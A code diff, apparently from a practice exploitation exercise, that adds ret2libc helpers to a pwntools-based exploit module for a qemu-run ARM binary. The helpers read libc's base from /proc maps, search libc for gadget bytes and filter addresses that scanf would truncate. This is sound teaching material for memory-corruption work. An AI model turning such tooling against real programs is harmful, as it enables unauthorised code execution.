@@ -150,9 +150,54 @@ def runs_code(name: str) -> bool:
     return True
 
 
+
+# ---- libc（ret2libc 用）-----------------------------------------------------
+# 題材は No PIE でも libc のベースは qemu が固定する（実測 0x40860000）。
+# ただし値を焼き込むと環境が変わったときに黙って壊れるので、起動中プロセスの
+# /proc/<pid>/maps から取る。
+LIBC_PATH = "/usr/arm-linux-gnueabihf/lib/libc.so.6"
+
+
+def libc_base(pid: int, tries: int = 50) -> int:
+    """qemu プロセスの maps からゲスト libc のベースを取る（qemu はゲストを自分に写す）。"""
+    import time
+
+    for _ in range(tries):
+        try:
+            with open(f"/proc/{pid}/maps") as fp:
+                for line in fp:
+                    if "libc.so.6" in line:
+                        return int(line.split("-")[0], 16)
+        except FileNotFoundError:
+            pass
+        time.sleep(0.02)
+    raise RuntimeError("libc のベースが取れない（maps を読めていない）")
+
+
+def libc_elf():
+    from pwn import ELF
+
+    return ELF(LIBC_PATH, checksec=False)
+
+
+def find_gadget(pattern: bytes, lo: int = 0x1000) -> int:
+    """libc の中からバイト列を探してオフセットを返す（0x1000 未満のヘッダは除く）。"""
+    with open(LIBC_PATH, "rb") as fp:
+        data = fp.read()
+    off = data.find(pattern, lo)
+    if off < 0:
+        raise RuntimeError(f"ガジェットが見つからない: {pattern.hex()}")
+    return off
+
+
+def clean_addr(addr: int) -> bool:
+    """scanf("%s") が切らない4バイトか（0x09-0x0d と 0x20 を含まない）。"""
+    return not any(b in (9, 10, 11, 12, 13, 32) for b in addr.to_bytes(4, "little"))
+
 __all__ = [
     "OFF_PC", "OFF_SHELLCODE", "GADGET_JUMP_SP", "EXIT_CODE",
     "shellcode", "gadget_address", "elf_facts", "checksec", "preflight",
     "make_payload", "runs_code",
+    "LIBC_PATH", "libc_base", "libc_elf", "find_gadget", "clean_addr",
     "binary", "process", "spawn", "asm", "flat", "p32", "log",
 ]
